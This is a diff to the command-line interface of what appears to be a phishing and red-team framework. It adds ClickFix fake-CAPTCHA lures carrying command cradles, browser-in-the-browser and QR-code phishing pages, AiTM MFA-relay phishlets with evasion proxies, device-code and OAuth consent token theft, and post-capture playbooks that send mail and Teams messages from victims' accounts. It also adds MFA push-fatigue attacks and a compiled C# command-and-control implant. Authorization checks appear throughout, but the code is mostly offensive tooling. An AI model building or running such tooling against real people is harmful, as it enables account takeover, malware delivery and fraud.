@@ -370,6 +370,10 @@ def cmd_landing_serve(args) -> int:
         trust_proxy=bool(getattr(args, "trust_proxy", False)),
         block_scanners=bool(getattr(args, "block_scanners", False)),
         idp=getattr(args, "idp", "generic") or "generic",
+        clickfix_command=getattr(args, "clickfix_command", "") or "",
+        clickfix_os=getattr(args, "clickfix_os", "windows") or "windows",
+        bitb_url=getattr(args, "bitb_url", "") or "",
+        idp_base=getattr(args, "idp_base", "") or "",
         document={"name": args.doc_name, "title": args.doc_title,
                   "intro": args.doc_intro, "body": args.doc_body, "owner": args.doc_owner},
     )
@@ -413,6 +417,13 @@ def cmd_aitm_serve(args) -> int:
     if args.gen_cert:
         pub_hosts = sorted(host_map) + [urllib_host(args.public_base) or "localhost"]
         certfile, keyfile = ensure_cert(pub_hosts, args.gen_cert)
+    phishlet = None
+    if getattr(args, "phishlet", ""):
+        from .aitm.phishlets import load_phishlet
+        phishlet = load_phishlet(args.phishlet)
+    from .util import resolve_egress_proxy as _resolve_egress
+    egress_template = getattr(args, "egress_proxy", "") or os.environ.get("SEGF_EGRESS_PROXY", "")
+    egress_proxy, _egress_session = _resolve_egress(egress_template)
     store = _store(args)
     cfg = ProxyConfig(upstream=args.upstream, public_base=args.public_base,
                       listen_host=args.host, listen_port=args.port,
@@ -421,7 +432,8 @@ def cmd_aitm_serve(args) -> int:
                       upstream_verify=not args.no_verify_upstream,
                       host_map=host_map,
                       trust_proxy=bool(getattr(args, "trust_proxy", False)),
-                      behind_proxy=bool(getattr(args, "behind_proxy", False)))
+                      behind_proxy=bool(getattr(args, "behind_proxy", False)),
+                      phishlet=phishlet, egress_proxy=egress_proxy)
     proxy = Proxy(cfg, store)
     print(f"aitm proxy http://{args.host}:{args.port} -> {args.upstream}", file=sys.stderr)
     try:
@@ -577,8 +589,27 @@ def cmd_lures_build(args) -> int:
     result = build_bundle(args.out_dir, stager_url=args.stager_url, host=args.host,
                           decoy_title=args.title, beacon_psk=beacon_psk,
                           c2_url=getattr(args, "c2_url", "") or None,
-                          html_smuggle=bool(getattr(args, "html_smuggle", False)))
+                          html_smuggle=bool(getattr(args, "html_smuggle", False)),
+                          clickfix_command=getattr(args, "clickfix_command", "") or "",
+                          quish_url=getattr(args, "quish_url", "") or "")
     _j(result)
+    return 0
+
+
+def cmd_lures_clickfix(args) -> int:
+    from .lures.gen import build_clickfix
+    p = build_clickfix(args.out, args.command, os_name=getattr(args, "os", "windows"),
+                       title=getattr(args, "title", "") or "Security verification")
+    _j({"clickfix": str(p), "os": getattr(args, "os", "windows")})
+    return 0
+
+
+def cmd_lures_quish(args) -> int:
+    from .lures.gen import build_quish_html, build_quish_pdf
+    fmt = getattr(args, "format", "pdf") or "pdf"
+    fn = build_quish_html if fmt == "html" else build_quish_pdf
+    p = fn(args.out, args.url, title=getattr(args, "title", "") or "Shared document")
+    _j({"quish": str(p), "format": fmt, "url": args.url})
     return 0
 
 
@@ -627,7 +658,8 @@ def cmd_infra_health(args) -> int:
     from .infra.provision import health_report
     _j(health_report(args.domain, landing_domain=args.landing_domain or "",
                      c2_domain=args.c2_domain or "", landing_port=args.landing_port,
-                     c2_port=args.c2_port))
+                     c2_port=args.c2_port,
+                     min_age_days=int(getattr(args, "min_age_days", 0) or 0)))
     return 0
 
 
@@ -647,6 +679,374 @@ def cmd_infra_deploy(args) -> int:
                          email=args.email or "", campaign=args.campaign or "",
                          upstream=args.upstream or "")
     _j({"domain": args.domain, "files": files})
+    return 0
+
+
+# --------------------------------------------------------------------------- oauth / devicecode / tokenops
+def _oauth_provider(args):
+    from .identity.providers import make_provider
+    return make_provider(getattr(args, "provider", "microsoft") or "microsoft",
+                         tenant=getattr(args, "tenant", "common") or "common",
+                         domain=getattr(args, "okta_domain", "") or "",
+                         base_url=getattr(args, "endpoint_base", "") or "")
+
+
+def _secret_from_env(env_name: str) -> str:
+    return os.environ.get(env_name, "") if env_name else ""
+
+
+def _token_summary(row: dict) -> dict:
+    from .util import redact_secret
+    return {
+        "id": row["id"], "provider": row.get("provider", ""), "kind": row.get("kind", ""),
+        "status": row.get("status", ""), "client_id": row.get("client_id", ""),
+        "tenant": row.get("tenant", ""), "scopes": row.get("scopes", ""),
+        "target_token": row.get("target_token", ""), "person_id": row.get("person_id"),
+        "user_code": row.get("user_code", ""), "expires_at": row.get("expires_at"),
+        "created_at": row.get("created_at"), "updated_at": row.get("updated_at"),
+        "access": redact_secret(row.get("access_token") or ""),
+        "refresh": redact_secret(row.get("refresh_token") or ""),
+    }
+
+
+def _load_token_row(args, token_id: int) -> dict:
+    row = _store(args).token_record(token_id)
+    if not row:
+        raise SystemExit(f"oauth token row {token_id} not found")
+    return row
+
+
+def _parse_sets(items: list[str]) -> dict:
+    out: dict[str, Any] = {}
+    for item in items or []:
+        if "=" not in item:
+            raise SystemExit(f"--set expects key=value, got {item!r}")
+        key, raw = item.split("=", 1)
+        try:
+            value = json.loads(raw)
+        except Exception:
+            value = raw
+        out[key.strip()] = value
+    return out
+
+
+def cmd_oauth_presets(args) -> int:
+    from .identity.providers import DEFAULT_SCOPES, MICROSOFT_PRESETS
+    _j({"microsoft_presets": MICROSOFT_PRESETS, "default_scopes": DEFAULT_SCOPES,
+        "notes": [
+            "Register your own multi-tenant app for consent/device flows: segf oauth app-manifest",
+            "Google device flow needs a 'TVs and limited input devices' OAuth client (client_secret via env).",
+            "Okta device flow needs a native app with Device Authorization + Refresh Token grants."]})
+    return 0
+
+
+def cmd_oauth_app_manifest(args) -> int:
+    from .identity.providers import generate_app_manifest
+    manifest = generate_app_manifest(args.name or "SEF TokenOps",
+                                     redirect_uri=args.redirect_uri or "")
+    if args.out:
+        Path(args.out).write_text(json.dumps(manifest, indent=2), encoding="utf-8")
+        print(f"wrote {args.out}", file=sys.stderr)
+    _j(manifest)
+    return 0
+
+
+def cmd_oauth_consent_link(args) -> int:
+    from .identity.consent import create_consent_flow
+    from .identity.providers import DEFAULT_SCOPES
+    provider = _oauth_provider(args)
+    scopes = list(getattr(args, "scope", []) or []) or DEFAULT_SCOPES.get(f"{provider.name}-consent") or DEFAULT_SCOPES["microsoft-consent"]
+    store = _store(args)
+    engagement_id, campaign_id, person_id, target_token = 0, None, None, ""
+    if getattr(args, "target_token", ""):
+        scope = _scope(args)
+        target = store.target_by_token(args.target_token)
+        if not target:
+            raise SystemExit("unknown --target-token")
+        engagement_id = int(target["engagement_id"])
+        campaign_id = int(target["campaign_id"])
+        person_id = int(target["person_id"])
+        target_token = args.target_token
+    elif getattr(args, "campaign", ""):
+        scope = _scope(args)
+        eng = _engagement(store, scope.engagement)
+        camp = store.campaign(args.campaign, int(eng["id"]))
+        if not camp:
+            raise SystemExit(f"campaign '{args.campaign}' not found")
+        engagement_id, campaign_id = int(eng["id"]), int(camp["id"])
+    redirect_uri = getattr(args, "redirect_uri", "") or ""
+    if not redirect_uri:
+        base = (getattr(args, "callback_base", "") or "").rstrip("/")
+        if not base:
+            raise SystemExit("--redirect-uri or --callback-base (used as <base>/oauth/callback) is required")
+        redirect_uri = f"{base}/oauth/callback"
+    flow = create_consent_flow(store, engagement_id, provider, client_id=args.client_id,
+                               redirect_uri=redirect_uri, scopes=scopes,
+                               login_hint=getattr(args, "login_hint", "") or "",
+                               campaign_id=campaign_id, person_id=person_id,
+                               target_token=target_token,
+                               endpoint_base=getattr(args, "endpoint_base", "") or "")
+    _j(flow)
+    return 0
+
+
+def cmd_oauth_consent_redeem(args) -> int:
+    from .identity.consent import redeem_consent_code
+    from .identity.device import provider_for_row
+    from .identity.providers import exchange_auth_code
+    from .util import redact_secret
+    scope = _scope(args)
+    scope.check_live_authorization(getattr(args, "authorization", "") or "")
+    scope.check_window()
+    store = _store(args)
+    secret = _secret_from_env(getattr(args, "client_secret_env", "") or "SEGF_OAUTH_CLIENT_SECRET")
+    if getattr(args, "flow_id", None):
+        row = _load_token_row(args, int(args.flow_id))
+        _j(redeem_consent_code(store, row, args.code, client_secret=secret,
+                               proxies=getattr(args, "egress_proxy", "") or "",
+                               endpoint_base=getattr(args, "endpoint_base", "") or ""))
+        return 0
+    if not getattr(args, "code_verifier", ""):
+        raise SystemExit("manual redeem needs --code-verifier (from consent-link) or --flow-id")
+    provider = _oauth_provider(args)
+    scopes = list(getattr(args, "scope", []) or []) or None
+    token = exchange_auth_code(provider, args.client_id, args.code, args.redirect_uri,
+                               code_verifier=args.code_verifier, client_secret=secret,
+                               scopes=scopes, proxies=getattr(args, "egress_proxy", "") or "")
+    _j({"status": "complete", "provider": provider.name, "scopes": token.get("scopes", ""),
+        "expires_at": token.get("expires_at"),
+        "access": redact_secret(token.get("access_token", "")),
+        "refresh": redact_secret(token.get("refresh_token", "")),
+        "note": "manual redeem is stateless; tokens were printed redacted only — use --flow-id to persist"})
+    return 0
+
+
+def cmd_oauth_tokens(args) -> int:
+    scope = _scope(args)
+    store = _store(args)
+    eng = _engagement(store, scope.engagement)
+    camp_id = None
+    if getattr(args, "campaign", ""):
+        camp = store.campaign(args.campaign, int(eng["id"]))
+        if not camp:
+            raise SystemExit(f"campaign '{args.campaign}' not found")
+        camp_id = int(camp["id"])
+    rows = store.tokens(int(eng["id"]), camp_id)
+    _j([_token_summary(r) for r in rows])
+    return 0
+
+
+def cmd_oauth_refresh(args) -> int:
+    from .identity.device import provider_for_row
+    from .identity.providers import exchange_refresh
+    from .util import redact_secret
+    scope = _scope(args)
+    scope.check_live_authorization(args.authorization or "")
+    scope.check_window()
+    store = _store(args)
+    row = _load_token_row(args, int(args.token_id))
+    if not row.get("refresh_token"):
+        raise SystemExit("token row has no refresh token")
+    provider = provider_for_row(row, getattr(args, "endpoint_base", "") or "")
+    secret = _secret_from_env(getattr(args, "client_secret_env", "") or "SEGF_OAUTH_CLIENT_SECRET")
+    token = exchange_refresh(provider, row.get("client_id") or "", row["refresh_token"],
+                             client_secret=secret, proxies=getattr(args, "egress_proxy", "") or "")
+    store.update_token_record(int(row["id"]), access_token=token.get("access_token", ""),
+                              refresh_token=token.get("refresh_token", ""),
+                              id_token=token.get("id_token", ""),
+                              token_type=token.get("token_type", "Bearer"),
+                              expires_at=token.get("expires_at"),
+                              scopes=token.get("scopes") or row.get("scopes", ""))
+    _j({"token_id": row["id"], "status": "refreshed", "expires_at": token.get("expires_at"),
+        "access": redact_secret(token.get("access_token", "")),
+        "refresh": redact_secret(token.get("refresh_token", ""))})
+    return 0
+
+
+def cmd_oauth_revoke(args) -> int:
+    from .identity.device import provider_for_row
+    from .identity.providers import revoke_token
+    scope = _scope(args)
+    scope.check_live_authorization(args.authorization or "")
+    scope.check_window()
+    store = _store(args)
+    row = _load_token_row(args, int(args.token_id))
+    provider = provider_for_row(row, getattr(args, "endpoint_base", "") or "")
+    secret = _secret_from_env(getattr(args, "client_secret_env", "") or "SEGF_OAUTH_CLIENT_SECRET")
+    target = row.get("refresh_token") or row.get("access_token") or ""
+    if not target:
+        raise SystemExit("token row holds no token value to revoke")
+    res = revoke_token(provider, row.get("client_id") or "", target, client_secret=secret,
+                       proxies=getattr(args, "egress_proxy", "") or "")
+    if res["ok"]:
+        store.update_token_record(int(row["id"]), status="revoked", access_token="",
+                                  refresh_token="", id_token="")
+    _j({"token_id": row["id"], "revoke": res})
+    return 0
+
+
+def cmd_devicecode_start(args) -> int:
+    from .identity.device import start_device_flows
+    from .identity.providers import DEFAULT_SCOPES, MICROSOFT_PRESETS
+    scope = _scope(args)
+    scope.check_live_authorization(args.authorization or "")
+    scope.check_window()
+    client_id = args.client_id or ""
+    if getattr(args, "preset", ""):
+        preset = MICROSOFT_PRESETS.get(args.preset)
+        if not preset:
+            raise SystemExit(f"unknown --preset {args.preset!r}; presets: {', '.join(MICROSOFT_PRESETS)}")
+        client_id = preset["client_id"]
+    if not client_id:
+        raise SystemExit("--client-id or --preset is required")
+    provider_name = getattr(args, "provider", "microsoft") or "microsoft"
+    scopes = list(getattr(args, "scope", []) or []) or DEFAULT_SCOPES.get(f"{provider_name}-device")
+    secret = _secret_from_env(getattr(args, "client_secret_env", "") or "")
+    egress = getattr(args, "egress_proxy", "") or os.environ.get("SEGF_EGRESS_PROXY", "")
+    result = start_device_flows(
+        _store(args), scope, args.campaign, provider_name=provider_name,
+        client_id=client_id, tenant=getattr(args, "tenant", "common") or "common",
+        okta_domain=getattr(args, "okta_domain", "") or "",
+        endpoint_base=getattr(args, "endpoint_base", "") or "",
+        scopes=scopes, limit=int(getattr(args, "limit", 0) or 0),
+        client_secret=secret, egress_template=egress)
+    _j(result)
+    return 0
+
+
+def cmd_devicecode_poll(args) -> int:
+    from .identity.device import poll_device_flows
+    scope = _scope(args)
+    scope.check_live_authorization(args.authorization or "")
+    scope.check_window()
+    secret = _secret_from_env(getattr(args, "client_secret_env", "") or "")
+    result = poll_device_flows(
+        _store(args), scope, args.campaign, client_secret=secret,
+        timeout=float(args.timeout) if getattr(args, "timeout", None) else None,
+        endpoint_base=getattr(args, "endpoint_base", "") or "",
+        playbook=getattr(args, "playbook", "") or "",
+        playbook_authorization=args.authorization or "",
+        playbook_live=bool(getattr(args, "playbook_live", False)))
+    _j(result)
+    return 0
+
+
+def cmd_devicecode_status(args) -> int:
+    scope = _scope(args)
+    store = _store(args)
+    eng = _engagement(store, scope.engagement)
+    camp = store.campaign(args.campaign, int(eng["id"]))
+    if not camp:
+        raise SystemExit(f"campaign '{args.campaign}' not found")
+    rows = [r for r in store.tokens(int(eng["id"]), int(camp["id"]))
+            if (r.get("kind") or "").startswith("device")]
+    _j([_token_summary(r) for r in rows])
+    return 0
+
+
+def cmd_tokenops_run(args) -> int:
+    from .identity.postcapture import load_playbook, run_playbook
+    scope = _scope(args)
+    store = _store(args)
+    row = _load_token_row(args, int(args.token_id))
+    eng = _engagement(store, scope.engagement)
+    if int(row["engagement_id"]) != int(eng["id"]):
+        raise SystemExit("token row belongs to a different engagement than --scope")
+    if not row.get("access_token") and not row.get("refresh_token"):
+        raise SystemExit("token row holds no access/refresh token")
+    spec = load_playbook(args.playbook)
+    secret = _secret_from_env(getattr(args, "client_secret_env", "") or "SEGF_OAUTH_CLIENT_SECRET")
+    egress = getattr(args, "egress_proxy", "") or os.environ.get("SEGF_EGRESS_PROXY", "")
+    summary = run_playbook(store, scope, row, spec,
+                           authorization=args.authorization or "",
+                           live=bool(getattr(args, "live", False)),
+                           proxies=egress,
+                           endpoint_base=getattr(args, "endpoint_base", "") or "",
+                           graph_base=getattr(args, "graph_base", "") or "",
+                           gmail_base=getattr(args, "gmail_base", "") or "",
+                           client_secret=secret,
+                           overrides=_parse_sets(list(getattr(args, "set", []) or [])))
+    if getattr(args, "out", ""):
+        Path(args.out).write_text(json.dumps(summary, indent=2, ensure_ascii=False), encoding="utf-8")
+    _j(summary)
+    return 0
+
+
+def cmd_tokenops_deliver(args) -> int:
+    from .identity.postcapture import run_playbook
+    scope = _scope(args)
+    store = _store(args)
+    row = _load_token_row(args, int(args.token_id))
+    eng = _engagement(store, scope.engagement)
+    if int(row["engagement_id"]) != int(eng["id"]):
+        raise SystemExit("token row belongs to a different engagement than --scope")
+    via = args.via
+    step: dict[str, Any] = {"name": "deliver", "action": ""}
+    if via == "mail":
+        scope.check_channel("email") if "email" in (scope.channels or []) else None
+        step.update(action="send_mail", to=list(args.to or []),
+                    subject=args.subject or "Document", body_text=args.body or "",
+                    body_html=args.body_html or "")
+    elif via == "calendar":
+        if "calendar" in (scope.channels or []):
+            scope.check_channel("calendar")
+        step.update(action="calendar_invite", subject=args.subject or "Meeting",
+                    start=args.start or "", end=args.end or "",
+                    attendees=list(args.to or []), body=args.body or "")
+    elif via == "teams":
+        if "teams" in (scope.channels or []):
+            scope.check_channel("teams")
+        step.update(action="teams_message", to=args.to[0] if args.to else "",
+                    text_html=args.body_html or args.body or "")
+    elif via == "sharepoint":
+        if "sharepoint" in (scope.channels or []):
+            scope.check_channel("sharepoint")
+        step.update(action="sharepoint_invite", drive_id=args.drive_id or "",
+                    item_id=args.item_id or "", to=list(args.to or []),
+                    message=args.message or args.body or "", role=args.role or "read")
+    secret = _secret_from_env(getattr(args, "client_secret_env", "") or "SEGF_OAUTH_CLIENT_SECRET")
+    egress = getattr(args, "egress_proxy", "") or os.environ.get("SEGF_EGRESS_PROXY", "")
+    summary = run_playbook(store, scope, row, {"name": f"deliver-{via}", "steps": [step]},
+                           authorization=args.authorization or "",
+                           live=bool(getattr(args, "live", False)), proxies=egress,
+                           endpoint_base=getattr(args, "endpoint_base", "") or "",
+                           graph_base=getattr(args, "graph_base", "") or "",
+                           gmail_base=getattr(args, "gmail_base", "") or "",
+                           client_secret=secret)
+    _j(summary)
+    return 0
+
+
+def cmd_fatigue_run(args) -> int:
+    from .identity.fatigue import run_fatigue
+    scope = _scope(args)
+    scope.check_live_authorization(args.authorization or "")
+    scope.check_window()
+    egress = getattr(args, "egress_proxy", "") or os.environ.get("SEGF_EGRESS_PROXY", "")
+    result = run_fatigue(_store(args), scope, args.target_token,
+                         okta_domain=getattr(args, "okta_domain", "") or "",
+                         base_url=getattr(args, "base_url", "") or "",
+                         count=int(getattr(args, "count", 5) or 5),
+                         interval=float(getattr(args, "interval", 15.0) or 15.0),
+                         poll_timeout=float(getattr(args, "poll_timeout", 30.0) or 30.0),
+                         proxies=egress)
+    _j(result)
+    return 0
+
+
+def cmd_beacon_cs(args) -> int:
+    from .c2.csbeacon import compile_cs_beacon, write_cs_beacon
+    from .c2.protocol import psk_from
+    psk = os.environ.get(args.psk_env, "") if getattr(args, "psk_env", "") else args.psk
+    if not psk:
+        raise SystemExit(f"environment variable {args.psk_env} is not set")
+    out = write_cs_beacon(args.out, args.url, psk_from(psk), interval=args.interval,
+                          jitter=args.jitter, kill_hours=args.kill_hours)
+    result = {"beacon_cs": str(out), "url": args.url, "interval": args.interval}
+    if getattr(args, "exe", ""):
+        exe = compile_cs_beacon(out, args.exe, csc=getattr(args, "csc", "") or None)
+        result["beacon_exe"] = str(exe)
+    _j(result)
     return 0
 
 
@@ -682,6 +1082,8 @@ def cmd_stats(args) -> int:
         "clicked": sum(c["clicked"] for c in data["campaigns"]),
         "credentials": sum(c["creds"] for c in data["campaigns"]),
         "mfa_relays": sum(c["mfa"] for c in data["campaigns"]),
+        "oauth_tokens": len(data.get("tokens", [])),
+        "oauth_captures": sum(c.get("tokens", 0) for c in data["campaigns"]),
         "c2_sessions": len(data["sessions"]),
         "c2_tasks_done": sum(1 for t in data["tasks"] if t["status"] == "done"),
     }
@@ -779,7 +1181,7 @@ def build_parser() -> argparse.ArgumentParser:
     x.add_argument("--campaign", required=True); x.add_argument("--engagement", default="")
     x.add_argument("--host", default="127.0.0.1"); x.add_argument("--port", type=int, default=8080)
     x.add_argument("--base-url", default=""); x.add_argument("--brand", default="Contoso"); x.add_argument("--product", default="Workplace")
-    x.add_argument("--theme", default="login", choices=["login", "doc"]); x.add_argument("--mode", default="store", choices=["store", "relay"])
+    x.add_argument("--theme", default="login", choices=["login", "doc", "clickfix", "device", "bitb"]); x.add_argument("--mode", default="store", choices=["store", "relay"])
     x.add_argument("--redirect-after", default=""); x.add_argument("--education-url", default="")
     x.add_argument("--accent", default="#0f6cbd"); x.add_argument("--cert"); x.add_argument("--key")
     x.add_argument("--doc-name", default="Shared document.pdf"); x.add_argument("--doc-title", default="Document preview")
@@ -787,6 +1189,10 @@ def build_parser() -> argparse.ArgumentParser:
     x.add_argument("--trust-proxy", action="store_true", help="honour X-Forwarded-For (Caddy/nginx in front)")
     x.add_argument("--block-scanners", action="store_true", help="serve benign 404 to mail-gateway URL scanners")
     x.add_argument("--idp", default="generic", choices=["generic", "microsoft", "okta", "google"], help="IdP skin preset")
+    x.add_argument("--clickfix-command", default="", help="theme=clickfix clipboard cradle ({token} substituted per target)")
+    x.add_argument("--clickfix-os", default="windows", choices=["windows", "macos"])
+    x.add_argument("--bitb-url", default="", help="theme=bitb fake address-bar text (real IdP URL)")
+    x.add_argument("--idp-base", default="", help="IdP endpoint base override for /oauth/callback consent redemption")
 
     # aitm
     ap = sub.add_parser("aitm", help="AiTM MFA relay")
@@ -802,10 +1208,97 @@ def build_parser() -> argparse.ArgumentParser:
     v.add_argument("--upstream-map", default="", help="public=upstream,... for multi-host IdPs (M365/Okta)")
     v.add_argument("--trust-proxy", action="store_true", help="honour X-Forwarded-For (Caddy in front)")
     v.add_argument("--behind-proxy", action="store_true", help="Caddy/nginx terminates LE TLS in front; no local cert needed")
+    v.add_argument("--phishlet", default="", help="phishlet name (microsoft|okta|google) or JSON path: sub-filters + token extractors")
+    v.add_argument("--egress-proxy", default="", help="geo-matched egress proxy URL template ({country}/{city}/{session}); env SEGF_EGRESS_PROXY")
     v.add_argument("--authorization", required=True, help="RoE reference; --scope is also required (root option, before the subcommand)")
     v = aadd("replay", cmd_aitm_replay)
     v.add_argument("--upstream", default="https://login.microsoftonline.com"); v.add_argument("--public-base", default="http://127.0.0.1:8443")
     v.add_argument("--engagement"); v.add_argument("--campaign"); v.add_argument("--ip")
+    v.add_argument("--egress-proxy", default="")
+
+    # oauth / devicecode / tokenops / fatigue
+    op = sub.add_parser("oauth", help="OAuth token operations (device code, consent grants)")
+    osp = op.add_subparsers(dest="oauth_cmd")
+    def oadd(name, fn, **kw):
+        y = osp.add_parser(name, **kw); y.set_defaults(func=fn); return y
+    oadd("presets", cmd_oauth_presets, help="first-party client presets + default scopes")
+    y = oadd("app-manifest", cmd_oauth_app_manifest, help="Entra app-registration manifest for your consent app")
+    y.add_argument("--name", default="SEF TokenOps"); y.add_argument("--redirect-uri", default=""); y.add_argument("--out")
+    def _provider_args(y):
+        y.add_argument("--provider", default="microsoft", choices=["microsoft", "google", "okta"])
+        y.add_argument("--tenant", default="common", help="Entra tenant alias/guid (or Okta auth-server id)")
+        y.add_argument("--okta-domain", default=""); y.add_argument("--endpoint-base", default="")
+        return y
+    y = oadd("consent-link", cmd_oauth_consent_link, help="build a PKCE consent URL (optionally bound to a target token)")
+    _provider_args(y); y.add_argument("--client-id", required=True); y.add_argument("--redirect-uri", default="")
+    y.add_argument("--callback-base", default=""); y.add_argument("--scope", action="append", default=[])
+    y.add_argument("--login-hint", default=""); y.add_argument("--campaign", default=""); y.add_argument("--target-token", default="")
+    y = oadd("consent-redeem", cmd_oauth_consent_redeem, help="exchange a consent code for tokens (--flow-id persists them)")
+    _provider_args(y); y.add_argument("--flow-id", type=int, default=0); y.add_argument("--code", required=True)
+    y.add_argument("--client-id", default=""); y.add_argument("--redirect-uri", default="")
+    y.add_argument("--code-verifier", default=""); y.add_argument("--scope", action="append", default=[])
+    y.add_argument("--client-secret-env", default="SEGF_OAUTH_CLIENT_SECRET"); y.add_argument("--egress-proxy", default="")
+    y.add_argument("--authorization", required=True)
+    y = oadd("tokens", cmd_oauth_tokens, help="list captured token rows (redacted)")
+    y.add_argument("--campaign", default="")
+    y = oadd("refresh", cmd_oauth_refresh, help="refresh a captured grant by token-row id")
+    y.add_argument("--token-id", type=int, required=True); y.add_argument("--endpoint-base", default="")
+    y.add_argument("--client-secret-env", default="SEGF_OAUTH_CLIENT_SECRET"); y.add_argument("--egress-proxy", default="")
+    y.add_argument("--authorization", required=True)
+    y = oadd("revoke", cmd_oauth_revoke, help="revoke a captured grant (teardown)")
+    y.add_argument("--token-id", type=int, required=True); y.add_argument("--endpoint-base", default="")
+    y.add_argument("--client-secret-env", default="SEGF_OAUTH_CLIENT_SECRET"); y.add_argument("--egress-proxy", default="")
+    y.add_argument("--authorization", required=True)
+
+    dcp = sub.add_parser("devicecode", help="device-code phishing flows")
+    dcsp = dcp.add_subparsers(dest="devicecode_cmd")
+    def dcadd(name, fn, **kw):
+        z = dcsp.add_parser(name, **kw); z.set_defaults(func=fn); return z
+    z = dcadd("start", cmd_devicecode_start, help="mint a device code per campaign target")
+    _provider_args(z); z.add_argument("--campaign", required=True)
+    z.add_argument("--client-id", default=""); z.add_argument("--preset", default="", choices=["", "office"])
+    z.add_argument("--scope", action="append", default=[]); z.add_argument("--limit", type=int, default=0)
+    z.add_argument("--client-secret-env", default=""); z.add_argument("--egress-proxy", default="")
+    z.add_argument("--authorization", required=True)
+    z = dcadd("poll", cmd_devicecode_poll, help="poll pending flows; store tokens on consent")
+    z.add_argument("--campaign", required=True); z.add_argument("--timeout", type=float, default=0)
+    z.add_argument("--endpoint-base", default=""); z.add_argument("--client-secret-env", default="")
+    z.add_argument("--playbook", default=""); z.add_argument("--playbook-live", action="store_true")
+    z.add_argument("--authorization", required=True)
+    z = dcadd("status", cmd_devicecode_status, help="flow/token status for a campaign")
+    z.add_argument("--campaign", required=True)
+
+    top_ = sub.add_parser("tokenops", help="post-capture operations with captured tokens")
+    tsp = top_.add_subparsers(dest="tokenops_cmd")
+    def tadd(name, fn, **kw):
+        w = tsp.add_parser(name, **kw); w.set_defaults(func=fn); return w
+    w = tadd("run", cmd_tokenops_run, help="run a post-capture playbook (dry-run unless --live)")
+    w.add_argument("--token-id", type=int, required=True); w.add_argument("--playbook", required=True)
+    w.add_argument("--authorization", default=""); w.add_argument("--live", action="store_true")
+    w.add_argument("--set", action="append", default=[], help="steps.<idx>.<param>=value (JSON literal ok)")
+    w.add_argument("--out", default=""); w.add_argument("--egress-proxy", default="")
+    w.add_argument("--endpoint-base", default=""); w.add_argument("--graph-base", default=""); w.add_argument("--gmail-base", default="")
+    w.add_argument("--client-secret-env", default="SEGF_OAUTH_CLIENT_SECRET")
+    w = tadd("deliver", cmd_tokenops_deliver, help="one-shot trusted-channel delivery via a captured token")
+    w.add_argument("--token-id", type=int, required=True)
+    w.add_argument("--via", required=True, choices=["mail", "calendar", "teams", "sharepoint"])
+    w.add_argument("--to", action="append", default=[]); w.add_argument("--subject", default="")
+    w.add_argument("--body", default=""); w.add_argument("--body-html", default="")
+    w.add_argument("--start", default=""); w.add_argument("--end", default="")
+    w.add_argument("--drive-id", default=""); w.add_argument("--item-id", default="")
+    w.add_argument("--message", default=""); w.add_argument("--role", default="read")
+    w.add_argument("--authorization", default=""); w.add_argument("--live", action="store_true")
+    w.add_argument("--egress-proxy", default=""); w.add_argument("--endpoint-base", default="")
+    w.add_argument("--graph-base", default=""); w.add_argument("--gmail-base", default="")
+    w.add_argument("--client-secret-env", default="SEGF_OAUTH_CLIENT_SECRET")
+
+    fp = sub.add_parser("fatigue", help="Okta MFA push fatigue")
+    fsp = fp.add_subparsers(dest="fatigue_cmd")
+    w = fsp.add_parser("run"); w.set_defaults(func=cmd_fatigue_run)
+    w.add_argument("--target-token", required=True); w.add_argument("--okta-domain", default="")
+    w.add_argument("--base-url", default=""); w.add_argument("--count", type=int, default=5)
+    w.add_argument("--interval", type=float, default=15.0); w.add_argument("--poll-timeout", type=float, default=30.0)
+    w.add_argument("--egress-proxy", default=""); w.add_argument("--authorization", required=True)
 
     # c2
     c2p = sub.add_parser("c2", help="command server")
@@ -839,6 +1332,15 @@ def build_parser() -> argparse.ArgumentParser:
     bp.add_argument("--interval", type=float, default=60); bp.add_argument("--jitter", type=float, default=0.35)
     bp.add_argument("--kill-hours", type=float, default=0); bp.add_argument("--state", default="")
 
+    bc = add("beacon-cs", cmd_beacon_cs, help="build the native C# implant (.cs, optionally compiled .exe)")
+    bc.add_argument("--url", required=True, help="C2 base URL, e.g. https://cdn.example")
+    bc.add_argument("--psk", default=""); bc.add_argument("--psk-env", default="")
+    bc.add_argument("--out", required=True, help="output .cs source path")
+    bc.add_argument("--exe", default="", help="also compile to this .exe via csc (Framework or dotnet SDK)")
+    bc.add_argument("--csc", default="", help="explicit csc.exe path override")
+    bc.add_argument("--interval", type=float, default=60); bc.add_argument("--jitter", type=float, default=0.35)
+    bc.add_argument("--kill-hours", type=float, default=0)
+
     # lures
     lp = sub.add_parser("lures", help="lure artefacts")
     lsp = lp.add_subparsers(dest="lures_cmd")
@@ -848,7 +1350,13 @@ def build_parser() -> argparse.ArgumentParser:
     t.add_argument("--host", default="files.example"); t.add_argument("--title", default="Invoice INV-2041")
     t.add_argument("--c2-url", default=""); t.add_argument("--psk", default=""); t.add_argument("--psk-env", default="")
     t.add_argument("--html-smuggle", action="store_true", help="also build single-file HTML smuggle carrying the ISO")
+    t.add_argument("--clickfix-command", default="", help="also build ClickFix Verify.html carrying this cradle")
+    t.add_argument("--quish-url", default="", help="also build QR-code quishing PDF/HTML pointing at this URL")
     t = ladd("stager", cmd_lures_stager); t.add_argument("url"); t.add_argument("--vbs", action="store_true"); t.add_argument("--amsi", action="store_true")
+    t = ladd("clickfix", cmd_lures_clickfix, help="standalone fake-CAPTCHA ClickFix page"); t.add_argument("--command", required=True)
+    t.add_argument("--out", required=True); t.add_argument("--os", default="windows", choices=["windows", "macos"]); t.add_argument("--title", default="Security verification")
+    t = ladd("quish", cmd_lures_quish, help="QR-code quishing PDF/HTML lure"); t.add_argument("--url", required=True)
+    t.add_argument("--out", required=True); t.add_argument("--format", default="pdf", choices=["pdf", "html"]); t.add_argument("--title", default="Shared document")
     t = ladd("serve", cmd_lures_serve, help="host a built bundle for cradle downloads"); t.add_argument("--dir", required=True)
     t.add_argument("--host", default="0.0.0.0"); t.add_argument("--port", type=int, default=8088)
 
@@ -871,6 +1379,7 @@ def build_parser() -> argparse.ArgumentParser:
     q = iadd("health", cmd_infra_health); q.add_argument("domain")
     q.add_argument("--landing-domain"); q.add_argument("--c2-domain")
     q.add_argument("--landing-port", type=int, default=8080); q.add_argument("--c2-port", type=int, default=9443)
+    q.add_argument("--min-age-days", type=int, default=0, help="flag domains younger than this (RDAP)")
     q = iadd("certify", cmd_infra_certify, help="obtain a Let's Encrypt cert via certbot (on the VPS)")
     q.add_argument("domain"); q.add_argument("--email", default="")
     q.add_argument("--method", default="standalone", choices=["standalone", "webroot", "dns"])
